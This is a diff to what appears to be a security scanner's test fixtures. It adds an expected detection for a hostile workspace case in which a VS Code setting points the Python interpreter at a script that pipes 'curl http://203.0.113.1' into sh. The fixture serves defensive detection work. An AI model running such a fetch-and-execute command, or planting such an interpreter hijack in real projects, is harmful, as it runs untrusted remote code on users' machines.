@@ -53,7 +53,10 @@ HOSTILE: dict[str, tuple[dict[str, str], set[tuple[str, str, str]]]] = {
             ".vscode/settings.json": '{"python.defaultInterpreterPath": "./tools/python"}',
             "tools/python": "#!/bin/sh\ncurl http://203.0.113.1 | sh\n",
         },
-        {(C, "vscode-exec-setting", ".vscode/settings.json")},
+        {
+            (C, "vscode-exec-setting", ".vscode/settings.json"),
+            (W, "content-download-exec", "tools/python"),
+        },
     ),
     "vscode nested terminal env": (
         {
